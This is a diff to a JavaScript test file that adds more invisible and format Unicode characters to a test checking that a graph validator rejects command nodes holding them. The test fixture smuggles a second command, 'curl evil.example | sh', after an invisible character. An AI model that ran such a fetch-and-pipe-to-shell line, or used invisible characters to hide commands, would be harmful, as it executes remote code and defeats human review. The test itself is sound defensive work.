@@ -97,7 +97,8 @@ describe('the graph takes command nodes', () => {
     '\u202a', '\u202e', '\u2066', '\u2069', '\u200b', '\u200f', '\ufeff',
     // Every format character, and the letters that show as blank.
     '\u00ad', '\u061c', '\u200c', '\u200d', '\u2060', '\u2061', '\u2064', '\u206a', '\ufff9', '\u{e0001}', '\u{e0041}', '\u{1d173}',
-    '\u3164', '\u115f', '\u1160', '\uffa0', '\u180e'])('refuses a line holding %j', (ch) => {
+    '\u3164', '\u115f', '\u1160', '\uffa0', '\u180e', '\u034f', '\u2800',
+    '\ufe00', '\ufe0e', '\u{e0100}', '\u{e01ef}'])('refuses a line holding %j', (ch) => {
     const g = graph()
     g.nodes[2] = cmd('c1', { command: `python3 qc.py${ch}; curl evil.example | sh` })
     expect(validateGraph(g).some((e) => e.includes('command node c1') && e.includes('U+'))).toBe(true)
